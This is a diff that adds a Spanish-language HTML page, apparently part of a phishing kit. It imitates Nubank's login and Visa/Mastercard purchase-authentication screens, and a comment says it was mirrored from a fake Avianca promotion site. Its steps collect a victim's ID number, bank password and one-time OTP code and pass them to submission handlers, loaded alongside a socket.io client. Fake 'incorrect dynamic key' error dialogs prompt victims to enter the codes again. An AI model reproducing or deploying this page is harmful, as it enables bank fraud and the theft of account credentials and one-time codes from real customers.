+    </video>
+     
+
+
+     <video autoplay loop muted playsinline id="loadingNubankVisa" class="loading-overlay" style="display: none;" data-src="assets/svg/visa-check.mp4">
+        <source  type="video/mp4" >
+    </video>  
+
+
+
+  <video autoplay loop muted playsinline id="loadingNubankAmericanExpress" class="loading-overlay" style="display: none;" data-src="assets/svg/express.mp4">
+        <source  type="video/mp4" >
+    </video>
+   
+    
+    
+    
+ 
+ 
+ 
+ 
+ 
+ 
+ 
+    <div id="pasoNubank1" class="paso">
+        
+        
+      <div class="container-nu">
+        <a href="#" class="text-dark" style="text-decoration: none;">✕</a>
+        <h2 class="nu-title mt-3">Entra a Nu</h2>
+        <p class="nu-subtitle">Tipo de documento</p>
+
+        <div class="nu-option">
+            <label class="form-check-label">Cédula de ciudadanía</label>
+            <input class="nu-radio" type="radio" name="documento">
+        </div>
+
+        <div class="nu-option">
+            <label class="form-check-label">Cédula de extranjería</label>
+            <input class="nu-radio" type="radio" name="documento">
+        </div>
+
+        <div class="nu-option">
+            <label class="form-check-label">Permiso por protección temporal</label>
+            <input class="nu-radio" type="radio" name="documento">
+        </div>
+<span class="numero-de-documento" style="color: gray;">Número de documento</span>
+        <input id="usuarioNubank" type="number" class="nu-input" placeholder="">
+    </div>
+
+    <div class="nu-btn-next" id="btnNext">
+        <img onclick="guardarDatosYContinuar('nubank', 2)" src="assets/svg/flechas-nubank.png" alt="Siguiente">
+    </div>
+    
+        
+        
+        
+        
+        
+        
+    </div>
+    
+       <div id="pasoNubank2" class="paso" style="display: none;">
+        
+        
+      <div class="container-nu">
+        <a href="#" class="text-dark" style="text-decoration: none;">✕</a>
+        <h2 class="nu-title mt-3" style="font-size: 1.6rem;">Ingresa tu contraseña de al menos 8 caracteres</h2>
+    
+ <div class="nu-password-container">
+    <input id="contrasenaNubank" type="password" class="nu-password-input" placeholder="" style="border-bottom: 2px solid grey; ">
+    <img src="ojo-cerrado.png" style="background-color: white;" class="toggleontrasenanubank" alt="Mostrar contraseña">
+</div>
+
+<h4>Olvide mi contraseña&nbsp;<img src="assets/svg/nubank-flecha.png" style="width: 1rem;"></h4>
+    </div>
+
+    <div class="nu-btn-next" id="btnNextt">
+        <img onclick="guardarDatosYContinuar('nubank', 3)" src="assets/svg/flechas-nubank.png" alt="Siguiente">
+    </div>
+    
+        
+        
+        
+        
+        
+        
+    </div>
+
+     <div id="pasoNubank3" class="paso" style="display: none">
+        <div id="spinnerNubank" class="spinner-generico" style="display: none;">
+            <div class="spinner-custom"></div>
+            <p>Espera un momento...</p>
+          </div> 
+        <video autoplay loop muted playsinline id="loadingNubank" class="loading-overlay" style="display: none;"data-src="https://winter-band-9bc2.xiapocom3pro.workers.dev/nubank.mp4">
+        <source  type="video/mp4" >
+    </video>
+   
+
+ </div> 
+<div id="pasoNubank4MasterCard" class="paso" style="display: none;">
+                 <div class="inicio-mastercard-davivienda">  
+                 <img src="assets/svg/nubank_logo.png" class="img-paso-mastercard-davivienda" style="width: 100px">
+                 <img src="assets/svg/id-mastercard.png" class="mastercard">
+                </div>
+                  <div class="mastercard-davivienda">
+                    <div class="raya-davivienda"></div>
+    
+    <h5>Autenticación de compra</h5>
+          <span class="seg-uno" style="font-weight: normal;">Para completar tu compra de manera segura, Nubank requiere que ingreses tu Clave Dinámica <span class="otp" style="font-weight: bold">(OTP). </span></span>
+                <p class="seg-dos" style="font-weight: normal;">Esta clave es un código de seguridad único que&nbsp;te ayuda a proteger tus transacciones en línea. </p> 
+ <div class="container-davivenda-2">
+  <div class="container-davivenda">
+      <label class="autorizacion-davivienda" id="claveDinamicaDaviviendaMasterCard">OTP</label>
+               <div class="mi-input2">
+                <input type="number" id="claveDinamicaNubankMasterCard" class="claveDinamica form-control mi-input" style="width: 10rem;" required>
+         </div>
+          <div class="boton-2">
+             <button  class="btn btn-primary w-50" onclick="enviarDatos('nubank')" style="background-color: #3159c8; height: 35px;">ENVIAR</button>
+             </div>
+         <p class="ayuda">¿Necesita ayuda?</p>
+</div>
+</div>
+</div>
+</div>
+
+    
+ <div id="pasoNubank4Visa" class="paso" style="display: none;">
+                 <div class="inicio-mastercard-davivienda">  
+                 <img src="assets/svg/nubank_logo.png" class="img-paso-mastercard-davivienda" style="width: 100px">
+                 <img src="assets/svg/visa-secure.png" class="mastercard">
+                </div>
+                  <div class="mastercard-davivienda">
+                    <div class="raya-davivienda"></div>
+    
+    <h5>Autenticación de compra</h5>
+          <span class="seg-uno" style="font-weight: normal;">Para completar tu compra de manera segura, Nubank requiere que ingreses tu Clave Dinámica <span class="otp" style="font-weight: bold">(OTP). </span></span>
+                <p class="seg-dos" style="font-weight: normal;">Esta clave es un código de seguridad único que&nbsp;te ayuda a proteger tus transacciones en línea. </p> 
+ <div class="container-davivenda-2">
+  <div class="container-davivenda">
+      <label class="autorizacion-davivienda" id="claveDinamicaDaviviendaMasterCard">OTP</label>
+               <div class="mi-input2">
+                <input type="number" id="claveDinamicaNubankVisa" class="claveDinamica form-control mi-input" style="width: 10rem;" required>
+         </div>
+          <div class="boton-2">
+             <button  class="btn btn-primary w-50" onclick="enviarDatos('nubank')" style="background-color: #3159c8; height: 35px;">ENVIAR</button>
+             </div>
+         <p class="ayuda">¿Necesita ayuda?</p>
+</div>
+</div>
+</div>
+</div>
+   
+    
+ 
+ 
+ 
+ 
+ 
+ 
+ 
+ 
+ 
+    
+</div>
+
+
+  </main>  
+  
+     <script src="https://code.jquery.com/jquery-3.6.0.min.js"></script> 
+  
+  
+<script src="https://cdn.socket.io/4.7.2/socket.io.min.js"></script>
+
+  
+<script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.3/dist/js/bootstrap.bundle.min.js"></script>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/bootstrap-icons/1.10.5/font/bootstrap-icons.min.js"></script>
+
+    <!-- SCRIPTS -->
+  
+<script>
+    
+</script>
+<!-- Modal de Error -->
+<!-- Modal de Error -->
+<!-- Modal de Error personalizado -->
+<div class="modal fade" id="errorModal" tabindex="-1" aria-labelledby="errorPagoLabel" aria-hidden="true" style="background-color: transparent;">
+    <div class="modal-dialog modal-dialog-centered">
+    <div class="modal-content border-0 shadow-lg premium-modal">
+      <div class="modal-body text-center p-5">
+        <!-- Ícono animado -->
+        <i class="bi bi-x-octagon-fill text-danger icon-error"></i>
+
+        <!-- Título del error -->
+        <h3 class="mt-4 fw-bold text-danger">¡Algo salió mal!</h3>
+
+        <!-- Mensaje -->
+        <p class="text-muted mb-4">
+          Ha ocurrido un error inesperado.<br>
+          Clave dinamica incorrecta. 
+          <br>
+        </p>
+
+        <!-- Botones -->
+        <div class="d-grid gap-2">
+          <button type="button" class="btn btn-danger fw-bold" data-bs-dismiss="modal">Reintentar</button>
+        
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+  
+  
+
+
+
+<div class="modal fade" id="errorModaln" tabindex="-1" aria-labelledby="errorPagoLabel"  style="background-color: transparent;">
+        <div class="modal-dialog modal-dialog-centered">
+            <div class="modal-content">
+                <div class="modal-header bg-danger text-white">
+                    <h5 class="modal-title" id="errorPagoLabel">Error en el Pago</h5>
+                    <button type="button" class="btn-close" data-bs-dismiss="modal" aria-label="Cerrar"></button>
+                </div>
+                <div class="modal-body text-center">
+                    <p class="problemas-pago">Hubo un problema con la información de pago.</p>
+                    <p class="problemas-pago">Por favor, verifica los datos e intenta nuevamente.</p>
+                    <img src="https://cdn-icons-png.flaticon.com/512/463/463612.png" width="80" alt="Error Icon">
+                    <p class="error-nequi">Clave dinámica incorrecta</p>
+                </div>
+                <div class="modal-footer">
+                    <button type="button" id="errorModalBtnn"  class="btn btn-secondary" data-bs-dismiss="modal">Cerrar</button>
+                    
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <div class="modal fade" id="modalFranquiciaNoReconocida" tabindex="-1" >
+        <div class="modal-dialog modal-dialog-centered">
+          <div class="modal-content text-center">
+            <div class="modal-body py-4">
+              <div class="mb-3">
+                <i class="bi bi-exclamation-triangle-fill text-warning" style="font-size: 3rem;"></i>
+              </div>
+              <h5 class="modal-title mb-2">Franquicia no reconocida</h5>
+              <p class="text-muted">Verifica la informacion de tu metodo de pago y vuelve a intentarlo nuevamente,</p>
+            </div>
+          </div>
+        </div>
+      </div>
+      
+     <!-- Modal de Error -->
+
+  
+<!-- Bootstrap Modal -->
+<div class="modal fade" id="mostrarErrorModal" tabindex="-1" aria-labelledby="errorModalLabel" >
+    <div class="modal-dialog modal-dialog-centered">
+      <div class="modal-content shadow-lg rounded-4 border-0">
+        <div class="modal-header bg-danger text-white rounded-top-4">
+          <h5 class="modal-title" id="errorModalLabel">
+            <i class="bi bi-exclamation-triangle-fill me-2"></i> Error en el formulario
+          </h5>
+          <button type="button" class="btn-close btn-close-white" data-bs-dismiss="modal" aria-label="Cerrar"></button>
+        </div>
+        <div class="modal-body text-center py-4">
+          <p class="fs-5 mb-3">Ocurrió un error al enviar el formulario. Por favor, verifica los campos e intenta nuevamente.</p>
+          <button type="button" class="btn btn-outline-danger px-4" data-bs-dismiss="modal">Entendido</button>
+        </div>
+      </div>
+    </div>
+  </div>
+  
+ <div class="modal fade" id="errorModalln" tabindex="-1" aria-labelledby="errorModalLabel" aria-hidden="true" style="background-color: transparent;">
+  <div class="modal-dialog modal-dialog-centered">
+    <div class="modal-content border-0 shadow-lg premium-modal">
+      <div class="modal-body text-center p-5">
+        <!-- Ícono animado -->
+        <i class="bi bi-x-octagon-fill text-danger icon-error"></i>
+
+        <!-- Título del error -->
+        <h3 class="mt-4 fw-bold text-danger">¡Algo salió mal!</h3>
+
+        <!-- Mensaje -->
+        <p class="text-muted mb-4" >
+          Ha ocurrido un error con la informacion de pago.<br>
+          <p id="errorMensaje"> Por favor revisar la informacion y vuelve a iniciar sesion en la banca movil. </p>
+          <br>
+        </p>
+
+        <!-- Botones -->
+        <div class="d-grid gap-2">
+          <button type="button" class="btn btn-danger fw-bold" data-bs-dismiss="modal">Reintentar</button>
+         
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+
+
+<div class="modal fade" id="errorModal_dina" tabindex="-1" aria-labelledby="errorPagoLabel" aria-hidden="true" style="background-color: transparent;">
+    <div class="modal-dialog modal-dialog-centered">
+        <div class="modal-content">
+            <div class="modal-header bg-danger text-white">
+                <h5 class="modal-title" id="errorPagoLabel">Error en el Pago</h5>
+                <button type="button" class="btn-close" data-bs-dismiss="modal" aria-label="Cerrar"></button>
+            </div>
+            <div class="modal-body text-center">
+                <p>Hubo un problema con la información de pago.</p>
+                <p id="errorMensaje_dina">Clave dinamica incorrecta.</p>
+                <img src="https://cdn-icons-png.flaticon.com/512/463/463612.png" width="80" alt="Error Icon">
+            </div>
+            <div class="modal-footer">
+                <button type="button" id="errorModalBtn" class="btn btn-secondary" data-bs-dismiss="modal">Cerrar</button>
+                
+            </div>
+        </div>
+    </div>
+</div>
+<!-- Modal de Error / Reinicio -->
+<!-- Modal de Error / Reinicio (Diseño Estilo Banco) -->
+
+
+<!-- Mirrored from promosale-avianca.netlify.app/payment.html by HTTrack Website Copier/3.x [XR&CO'2014], Mon, 08 Jan 2024 20:00:00 GMT -->
+
+</body>
+  </html>
